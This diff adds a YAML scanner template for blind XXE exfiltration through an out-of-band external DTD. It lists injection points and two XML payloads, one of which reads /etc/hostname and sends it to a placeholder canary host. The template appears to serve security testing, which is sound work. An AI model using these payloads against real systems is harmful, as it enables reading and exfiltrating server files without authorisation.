@@ -1,0 +1,42 @@
+id: xxe-blind-oob-dtd
+vuln_class: xxe
+title: Blind XXE exfiltration via an out-of-band external DTD
+tech_signature:
+  surface:
+  - xml
+  - upload
+  - import
+  - soap
+  - api
+  - svg
+  backend:
+  - xml
+  - soap
+  - java
+  - dotnet
+  - libxml
+injection_points:
+- in: json-body
+  field: xml-document-body
+- in: multipart
+  field: file|xml|document
+payloads:
+- <?xml version="1.0"?><!DOCTYPE r [<!ENTITY % ext SYSTEM "http://OOB-CANARY-HOST/evil.dtd">
+  %ext;]><r>x</r>
+- <?xml version="1.0"?><!DOCTYPE r [<!ENTITY % p SYSTEM "file:///etc/hostname"><!ENTITY
+  % e SYSTEM "http://OOB-CANARY-HOST/?x=%p;"> %e;]><r>x</r>
+mutations: []
+oracle:
+  type: oob-interaction
+  signal: the XML parser fetches the attacker-hosted DTD / beacon URL (DNS or HTTP
+    hit on the canary host), optionally carrying exfiltrated file data in the query
+    string — proving blind external-entity resolution
+  detect:
+    oob_callback_received: true
+severity: high
+impact_class: true
+waf_bypass: false
+chaining: []
+sources:
+- corpus: payloadsallthethings
+  ref: XXE Injection/README.md
